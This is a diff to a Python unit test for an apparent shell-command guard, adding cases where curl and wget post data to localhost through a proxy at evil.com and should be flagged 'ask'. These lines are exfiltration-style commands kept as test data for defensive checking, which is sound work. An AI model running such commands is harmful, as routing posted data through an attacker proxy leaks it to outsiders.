@@ -132,6 +132,11 @@ class GuardTest(unittest.TestCase):
             ("wget -H https://remote.com/x --post-file f localhost", self.feature, "ask"),
             ("curl -O https://remote.com/a -d x http://localhost", self.feature, "ask"),
             ("wget -O out --post-data x localhost:8080", self.feature, "allow"),
+            ("wget --post-data a -e http_proxy=evil.com:80 localhost", self.feature, "ask"),
+            ("curl -d a --proxy=evil.com localhost", self.feature, "ask"),
+            ("curl -d a -xevil.com localhost", self.feature, "ask"),
+            ("curl -sSo o.json -d a localhost", self.feature, "allow"),
+            ("wget -qO o.json --post-data a localhost", self.feature, "allow"),
         ])
 
     def test_secrets_ask(self):
